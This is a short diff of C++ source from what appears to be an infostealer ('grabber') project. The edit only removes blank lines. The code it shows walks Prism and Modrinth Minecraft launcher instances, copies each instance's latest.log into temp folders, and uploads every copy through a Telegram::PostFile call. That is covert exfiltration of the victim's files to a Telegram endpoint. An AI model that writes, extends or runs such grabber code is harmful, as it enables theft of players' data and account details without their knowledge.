@@ -28,18 +28,15 @@ namespace grab {
             if (!entry.is_directory()) continue;
 
             Debug::LogWarn(entry.path().string());
-
             fs::path logPath = entry.path() / "minecraft" / "logs" / "latest.log";
 
             if (!fs::exists(logPath))
                 continue;
 
             std::string instanceName = entry.path().filename().string();
-
             fs::path destination = fs::path(tempEnv) / "juni_prism" / (instanceName + "_log_prism.txt");
 
             fs::create_directories(destination.parent_path());
-
             fs::copy_file(logPath, destination, fs::copy_options::overwrite_existing);
 
             Telegram::PostFile(destination.string());
@@ -65,7 +62,6 @@ namespace grab {
                 continue;
 
             Debug::LogWarn(entry.path().string());
-
             fs::path logPath = entry.path() / "logs" / "latest.log";
 
             if (!fs::exists(logPath)) continue;
@@ -73,9 +69,7 @@ namespace grab {
             std::string instanceName = entry.path().filename().string();
 
             fs::path destination = fs::path(tempEnv) / "juni_modrinth" / (instanceName + "_log_modrinth.txt");
-
             fs::create_directories(destination.parent_path());
-
             fs::copy_file(logPath, destination, fs::copy_options::overwrite_existing);
 
             Telegram::PostFile(destination.string());
